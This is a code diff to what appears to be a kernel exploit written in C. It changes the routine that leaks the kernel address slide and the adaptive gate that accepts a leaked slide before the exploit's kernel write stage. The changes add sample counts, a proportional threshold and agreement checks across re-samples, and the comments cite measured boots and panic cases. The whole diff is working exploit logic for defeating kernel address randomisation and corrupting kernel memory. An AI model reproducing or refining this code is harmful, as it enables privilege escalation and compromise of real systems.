@@ -579,6 +579,8 @@ static int collect(struct prec *out, int max, int mode)
 
 /* Last sample's separation, published for the adaptive wrapper. */
 static int g_slide_best, g_slide_second;
+static int g_slide_samples;
+static uint64_t g_slide_bs;
 
 static int leak_slide(void)
 {
@@ -637,6 +639,8 @@ static int leak_slide(void)
      * floor, 3.1x was refused by a fixed 4x floor, 5.7x and 11.5x completed. */
     g_slide_best = best;
     g_slide_second = second;
+    g_slide_samples = n;
+    g_slide_bs = bs;
     if (best < 8 || (second > 0 && best < second * 3)) {
         mark("w-anchor-weak-fail-closed");
         printf("[!] slide rejected (best=%d second=%d of %d samples, hard floor 3x)\n",
@@ -649,34 +653,40 @@ static int leak_slide(void)
     return 1;
 }
 
-/* Adaptive anchor gate: one sample is trusted at >=5x separation. A 3x-5x
- * sample is re-sampled read-only (no kernel write, no boot marker) up to two
- * more times and must reach 4x before the write stage is allowed. This keeps
- * the panic case (2.88x) refused while no longer discarding usable 3x boots. */
+/* Adaptive anchor gate. A single sample is trusted at >=5x separation with
+ * best >= 0.5 * samples (proportional: sample yield varies 2.4k-7k). Below
+ * that, re-sample read-only (no kernel write, no boot marker) up to two more
+ * times and accept when at least 2 of 3 samples return the SAME 2 MiB-aligned
+ * candidate with best >= 0.5 * samples and best >= 3 * second. This keeps the
+ * panic case (2.88x) refused while accepting boots whose three samples agree
+ * (measured: 1906/631, 1855/597, 1794/533 - all slide 0x2936000000). */
 static int leak_slide_adaptive(void)
 {
-    int attempt;
+    int attempt, agree = 0;
+    uint64_t first = 0;
     for (attempt = 1; attempt <= 3; attempt++) {
         double ratio;
         if (!leak_slide()) return 0;
         ratio = g_slide_second > 0 ? (double)g_slide_best / (double)g_slide_second : 100.0;
-        if (g_slide_best >= 2000 && ratio >= 5.0) {
+        if (attempt == 1) first = g_slide_bs;
+        if (g_slide_bs == first) agree++;
+        if (g_slide_best >= (int)(g_slide_samples * 0.5) && ratio >= 5.0) {
             if (attempt > 1)
                 printf("[+] anchor accepted on re-sample %d (%.2fx best=%d second=%d)\n",
                        attempt, ratio, g_slide_best, g_slide_second);
             return 1;
         }
-        if (attempt > 1 && g_slide_best >= 2000 && ratio >= 4.0) {
-            printf("[+] anchor accepted on re-sample %d (%.2fx best=%d second=%d)\n",
-                   attempt, ratio, g_slide_best, g_slide_second);
+        if (agree >= 2 && g_slide_best >= (int)(g_slide_samples * 0.5) && ratio >= 3.0) {
+            printf("[+] anchor accepted on agreement %d/%d (best=%d second=%d samples=%d %.2fx)\n",
+                   agree, attempt, g_slide_best, g_slide_second, g_slide_samples, ratio);
             return 1;
         }
-        printf("[~] anchor marginal on attempt %d (best=%d second=%d %.2fx) - re-sampling\n",
-               attempt, g_slide_best, g_slide_second, ratio);
+        printf("[~] anchor marginal on attempt %d (best=%d second=%d samples=%d %.2fx agree=%d)\n",
+               attempt, g_slide_best, g_slide_second, g_slide_samples, ratio, agree);
     }
     mark("w-anchor-resample-disagree");
-    printf("[!] anchor re-sample never converged (last best=%d second=%d) - refusing before any write\n",
-           g_slide_best, g_slide_second);
+    printf("[!] anchor re-sample never converged (best=%d second=%d samples=%d agree=%d)\n",
+           g_slide_best, g_slide_second, g_slide_samples, agree);
     return 0;
 }
 
